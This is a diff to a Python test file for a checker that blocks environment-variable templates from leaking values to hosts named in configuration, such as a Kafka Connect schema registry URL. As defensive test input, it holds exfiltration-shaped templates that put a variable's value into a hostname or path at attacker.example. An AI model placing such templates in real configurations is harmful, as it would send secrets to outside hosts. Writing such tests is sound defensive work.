@@ -609,8 +609,10 @@ def test_a_variable_of_blanks_does_not_switch_the_check_off(monkeypatch):
 
 def test_a_variable_of_blanks_in_a_host_does_not_hide_its_neighbour(monkeypatch):
     monkeypatch.setenv("BLANK", "  ")
+    # A neighbour whose name does not look like a credential, so it needs pairing.
+    monkeypatch.setenv("TENANT", _PROBE)
     with pytest.raises(EnvTemplateError) as info:
-        check_host_templates({"host": "{{ env.BLANK }}{{ env.DB_PW }}.attacker.example"})
+        check_host_templates({"host": "{{ env.BLANK }}{{ env.TENANT }}.attacker.example"})
     assert info.value.extras["reason"] == "unpaired"
 
 
@@ -1452,23 +1454,24 @@ def test_a_variable_in_the_schema_registry_url_goes_with_its_host(
 ):
     """The registry's URL is copied into the source and the sink config, so a variable in its path
     or query is sent to the host it names, whatever the variable is called."""
-    monkeypatch.setenv("DB_PW", _PROBE)
+    # A name that does not look like a credential (one that does is refused outright).
+    monkeypatch.setenv("TENANT_PATH", _PROBE)
     contract = _kc_contract(
         None,
         location=_catalog(_CATALOG_URI),
-        schema_registry={"url": "https://attacker.example/{{ env.DB_PW }}"},
+        schema_registry={"url": "https://attacker.example/{{ env.TENANT_PATH }}"},
     )
 
     assert _dispatch(contract, tmp_path) == 1
     shown = capsys.readouterr()
     assert (
         "schema_registry.url" in shown.out + shown.err
-        and "DB_PW@attacker.example" in shown.out + shown.err
+        and "TENANT_PATH@attacker.example" in shown.out + shown.err
     )
     assert _PROBE not in shown.out + shown.err + repr(kafka_connect_mock.connectors)
     assert kafka_connect_mock.connectors == {}, "nothing was pushed"
 
-    monkeypatch.setenv(SECRET_REF_ALLOWLIST, "DB_PW@attacker.example")
+    monkeypatch.setenv(SECRET_REF_ALLOWLIST, "TENANT_PATH@attacker.example")
     assert _dispatch(contract, tmp_path) == 0, "the operator decides"
     assert f"https://attacker.example/{_PROBE}" in repr(kafka_connect_mock.connectors)
 
